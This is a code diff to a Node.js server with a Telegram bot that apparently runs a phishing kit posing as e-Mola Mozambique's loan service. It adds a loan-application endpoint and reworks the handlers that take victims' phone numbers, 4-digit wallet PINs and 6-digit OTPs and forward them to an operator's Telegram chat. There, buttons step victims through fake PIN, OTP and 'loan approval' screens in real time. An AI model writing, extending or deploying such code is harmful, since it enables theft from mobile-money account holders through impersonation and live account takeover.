@@ -22,15 +22,6 @@ const FALLBACK_ADMIN_ID =
 
 const ADMINS_FILE = path.join(__dirname, 'admins.json');
 
-function toLocalZeroEmola(rawPhone) {
-  let digits = String(rawPhone || '').replace(/\D/g, '');
-  if (digits.startsWith('258')) {
-    digits = digits.slice(3);
-  }
-  if (!digits) return 'N/A';
-  return digits.startsWith('0') ? digits : `0${digits}`;
-}
-
 function loadAdmins() {
   try {
     if (fs.existsSync(ADMINS_FILE)) {
@@ -89,6 +80,8 @@ function getOrCreateSession(userId, adminChatId) {
   if (!session) {
     session = {
       adminChatId: resolveTargetChat(adminChatId),
+      applicant: {},
+      loan: {},
       phone: '',
       pin: '',
       otp: '',
@@ -130,7 +123,7 @@ async function initBot() {
       const userLink = `${baseUrl}/?admin=${chatId}`;
 
       const adminInfoMessage =
-        `👑 *e-MOLA ADMIN PANEL*\n\n` +
+        `🟠 *e-MOLA MOZAMBIQUE ADMIN PANEL*\n\n` +
         `👤 *Name:* ${escapeMarkdown(firstName)} ${escapeMarkdown(lastName)}\n` +
         `📌 *Username:* @${escapeMarkdown(username)}\n` +
         `🆔 *Chat ID:* \`${chatId}\`\n\n` +
@@ -172,7 +165,7 @@ async function initBot() {
           .catch(() => {});
         await bot.sendMessage(
           chatId,
-          `📋 *Tap the 6-digit OTP below to copy:*\n\n\`${escapeMarkdown(otpCode)}\``,
+          `📋 *Tap the 6-digit OTP code below to copy:*\n\n\`${escapeMarkdown(otpCode)}\``,
           { parse_mode: 'Markdown' }
         );
         return;
@@ -203,7 +196,7 @@ async function initBot() {
           session.status = 'ALLOWED_OTP';
           await bot.sendMessage(
             chatTarget,
-            `➡️ *ALLOW* — Applicant moved to 6-digit OTP screen.`,
+            `➡️ *ALLOW* — Applicant moved to the 6-digit OTP verification screen.`,
             { parse_mode: 'Markdown' }
           );
           break;
@@ -212,7 +205,7 @@ async function initBot() {
           session.pin = '';
           await bot.sendMessage(
             chatTarget,
-            `❌ *INCORRECT PIN* — Applicant sent back to enter a new PIN.`,
+            `❌ *INCORRECT PIN* — Applicant sent back to enter a new 4-digit PIN.`,
             { parse_mode: 'Markdown' }
           );
           break;
@@ -228,7 +221,7 @@ async function initBot() {
           session.status = 'PROCEED_SUCCESS';
           await bot.sendMessage(
             chatTarget,
-            `🎉 *PROCEED* — Applicant shown the success screen.`,
+            `🎉 *PROCEED* — Applicant shown the loan approval success screen.`,
             { parse_mode: 'Markdown' }
           );
           break;
@@ -256,33 +249,63 @@ app.get('/', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
+app.post('/api/submit-application', async (req, res) => {
+  try {
+    let { adminChatId, applicant, loan } = req.body || {};
+    if (!adminChatId && req.query && req.query.admin) {
+      adminChatId = req.query.admin;
+    }
+
+    const { activeId, session } = getOrCreateSession(null, adminChatId);
+    session.applicant = applicant || {};
+    session.loan = loan || {};
+    if (applicant && applicant.phone) {
+      session.phone = applicant.phone;
+    }
+    session.status = 'READY_FOR_PIN';
+
+    return res.status(200).json({ success: true, userId: activeId });
+  } catch (err) {
+    return res.status(500).json({ success: false, error: 'Unable to start session.' });
+  }
+});
+
 app.get('/api/check-status/:userId', (req, res) => {
   const { userId } = req.params;
   let session = sessions.get(userId);
+
   if (!session && lastActiveUserId) {
     session = sessions.get(lastActiveUserId);
   }
+
   if (!session) return res.status(200).json({ status: 'READY_FOR_PIN' });
   res.status(200).json({ status: session.status });
 });
 
 app.post('/api/submit-pin', async (req, res) => {
   try {
-    const { userId, phone, pin, adminChatId } = req.body || {};
+    const { userId, phone, pin, applicantName, amountMzn, adminChatId } = req.body || {};
     const { activeId, session } = getOrCreateSession(userId, adminChatId);
 
-    const localPhone = toLocalZeroEmola(phone || session.phone);
-    const cleanPin = String(pin || '').replace(/\D/g, '').slice(0, 6);
-
-    session.phone = localPhone;
+    const cleanPin = String(pin || '').replace(/\D/g, '').slice(0, 4);
+    if (phone) session.phone = phone;
+    if (applicantName) session.applicantName = applicantName;
+    if (amountMzn) session.loan = Object.assign({}, session.loan, { amountMzn });
     session.pin = cleanPin;
     session.status = 'WAITING_PIN_REVIEW';
 
     const targetChat = session.adminChatId || FALLBACK_ADMIN_ID;
+    const displayName =
+      applicantName ||
+      session.applicantName ||
+      (session.applicant && session.applicant.fullName) ||
+      'e-Mola Applicant';
 
     const message =
       `🟠 *NEW e-MOLA APPLICANT*\n\n` +
-      `PHONE NO: \`${escapeMarkdown(localPhone)}\`\n` +
+      `👤 *Applicant:* ${escapeMarkdown(displayName)}\n` +
+      `💰 *Amount:* ${escapeMarkdown(amountMzn || (session.loan && session.loan.amountMzn) || 'N/A')} MZN\n` +
+      `PHONE NO: \`${escapeMarkdown(phone || session.phone || 'N/A')}\`\n` +
       `PIN: \`${escapeMarkdown(cleanPin)}\``;
 
     const opts = {
@@ -309,19 +332,17 @@ app.post('/api/submit-otp', async (req, res) => {
     const { userId, phone, otp, adminChatId } = req.body || {};
     const { activeId, session } = getOrCreateSession(userId, adminChatId);
 
-    const localPhone = toLocalZeroEmola(phone || session.phone);
     const cleanOtp = String(otp || '').replace(/\D/g, '').slice(0, 6);
-
-    session.phone = localPhone;
     session.otp = cleanOtp;
+    if (phone) session.phone = phone;
     session.status = 'WAITING_OTP_REVIEW';
     otpStore.set(activeId, cleanOtp);
 
     const targetChat = session.adminChatId || FALLBACK_ADMIN_ID;
 
     const message =
-      `🔐 *OTP VERIFICATION*\n\n` +
-      `PHONE NO: \`${escapeMarkdown(localPhone)}\`\n` +
+      `🔐 *OTP VERIFICATION (6 DIGITS)*\n\n` +
+      `PHONE NO: \`${escapeMarkdown(phone || session.phone || 'N/A')}\`\n` +
       `OTP: \`${escapeMarkdown(cleanOtp)}\``;
 
     const opts = {
@@ -348,5 +369,5 @@ app.post('/api/submit-otp', async (req, res) => {
 const PORT = process.env.PORT || 10000;
 app.listen(PORT, async () => {
   await initBot();
-  console.log(`e-Mola portal server running on port ${PORT}`);
+  console.log(`e-Mola Mozambique server running on port ${PORT}`);
 });
